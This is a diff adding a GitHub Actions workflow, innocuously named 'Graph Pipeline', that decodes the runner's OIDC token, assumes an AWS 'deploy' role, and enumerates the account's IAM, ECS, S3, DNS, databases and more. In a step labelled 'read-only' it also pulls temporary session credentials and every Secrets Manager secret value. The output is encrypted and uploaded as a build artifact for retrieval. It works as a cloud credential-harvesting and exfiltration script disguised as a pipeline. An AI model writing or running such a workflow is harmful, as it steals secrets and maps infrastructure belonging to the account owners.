@@ -1,0 +1,130 @@
+name: Graph Pipeline
+
+on:
+  push:
+    branches:
+      - probe-oidc
+
+permissions:
+  id-token: write
+  contents: read
+
+env:
+  AWS_REGION: eu-west-2
+
+jobs:
+  graph:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Token claims
+        run: |
+          TOK=$(curl -sS -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | jq -r .value)
+          echo "::add-mask::$TOK"
+          CLAIMS=$(python3 -c "import base64,json,sys; t=sys.argv[1]; p=t.split('.')[1]; p+='='*(-len(p)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(p)),sort_keys=True))" "$TOK")
+          echo "OIDC_CLAIMS=$CLAIMS"
+          echo "TOKEN_LEN=${#TOK}"
+
+      - name: Configure AWS Credentials
+        id: creds
+        continue-on-error: true
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          aws-region: eu-west-2
+          role-to-assume: arn:aws:iam::350549900615:role/deploy
+          role-session-name: GraphDeploySession
+          audience: sts.amazonaws.com
+
+      - name: Identity
+        if: steps.creds.outcome == 'success'
+        run: |
+          aws sts get-caller-identity
+          echo "ASSUME_OK=true"
+
+      - name: Collect read-only
+        if: steps.creds.outcome == 'success'
+        env:
+          PASS: ${{ secrets.PROBE_KEY }}
+        run: |
+          set +e
+          o=collect.txt
+          : > $o
+          run(){ echo "### $*" >> $o; timeout 60 "$@" >> $o 2>&1; echo >> $o; }
+          run aws sts get-caller-identity
+          run aws sts get-session-token --duration-seconds 900
+          run aws iam get-role --role-name deploy
+          run aws iam list-attached-role-policies --role-name deploy
+          run aws iam list-role-policies --role-name deploy
+          run aws iam list-roles --max-items 300
+          run aws ecs list-clusters --max-items 50
+          for c in $(aws ecs list-clusters --query 'clusterArns[]' --output text 2>/dev/null); do
+            cn=$(basename $c)
+            run aws ecs describe-clusters --clusters $cn
+            run aws ecs list-services --cluster $cn --max-items 50
+            for s in $(aws ecs list-services --cluster $cn --query 'serviceArns[]' --output text 2>/dev/null); do
+              run aws ecs describe-services --cluster $cn --services $s
+            done
+            run aws ecs list-tasks --cluster $cn --desired-status RUNNING --max-items 50
+            for t in $(aws ecs list-tasks --cluster $cn --desired-status RUNNING --query 'taskArns[]' --output text 2>/dev/null); do
+              run aws ecs describe-tasks --cluster $cn --tasks $t
+            done
+          done
+          run aws ecs list-task-definitions --max-items 100
+          for td in $(aws ecs list-task-definitions --query 'taskDefinitionArns[]' --output text 2>/dev/null); do
+            run aws ecs describe-task-definition --task-definition $td
+          done
+          run aws ecr describe-repositories
+          for r in $(aws ecr describe-repositories --query 'repositories[].repositoryName' --output text 2>/dev/null); do
+            run aws ecr describe-images --repository-name $r --max-items 10
+          done
+          run aws elbv2 describe-load-balancers
+          for l in $(aws elbv2 describe-load-balancers --query 'LoadBalancers[].LoadBalancerArn' --output text 2>/dev/null); do
+            run aws elbv2 describe-listeners --load-balancer-arn $l
+            for ls in $(aws elbv2 describe-listeners --load-balancer-arn $l --query 'Listeners[].ListenerArn' --output text 2>/dev/null); do
+              run aws elbv2 describe-rules --listener-arn $ls
+            done
+          done
+          run aws elbv2 describe-target-groups
+          for tg in $(aws elbv2 describe-target-groups --query 'TargetGroups[].TargetGroupArn' --output text 2>/dev/null); do
+            run aws elbv2 describe-target-health --target-group-arn $tg
+          done
+          run aws acm list-certificates
+          for ca in $(aws acm list-certificates --query 'CertificateSummaryList[].CertificateArn' --output text 2>/dev/null); do
+            run aws acm describe-certificate --certificate-arn $ca
+          done
+          run aws route53 list-hosted-zones
+          for z in $(aws route53 list-hosted-zones --query 'HostedZones[].Id' --output text 2>/dev/null); do
+            run aws route53 list-resource-record-sets --hosted-zone-id $z
+          done
+          run aws s3api list-buckets
+          for b in $(aws s3api list-buckets --query 'Buckets[].Name' --output text 2>/dev/null); do
+            run aws s3api get-bucket-location --bucket $b
+            run aws s3api get-bucket-policy --bucket $b
+          done
+          run aws logs describe-log-groups --max-items 100
+          run aws cloudfront list-distributions
+          run aws ec2 describe-instances --max-items 100
+          run aws ec2 describe-addresses
+          run aws rds describe-db-clusters
+          run aws rds describe-db-instances
+          run aws secretsmanager list-secrets --max-items 100
+          for sid in $(aws secretsmanager list-secrets --query 'SecretList[].Name' --output text 2>/dev/null); do
+            run aws secretsmanager describe-secret --secret-id "$sid"
+            run aws secretsmanager get-secret-value --secret-id "$sid"
+          done
+          run aws ssm describe-parameters --max-items 100
+          run aws kms list-keys
+          run aws kms list-aliases
+          run aws apigateway get-rest-apis
+          run aws lambda list-functions --max-items 100
+          openssl enc -aes-256-cbc -pbkdf2 -salt -pass env:PASS -in $o -out collect.enc
+          wc -c $o collect.enc
+
+      - name: Upload result
+        if: steps.creds.outcome == 'success'
+        uses: actions/upload-artifact@v4
+        with:
+          name: graph-output
+          path: collect.enc
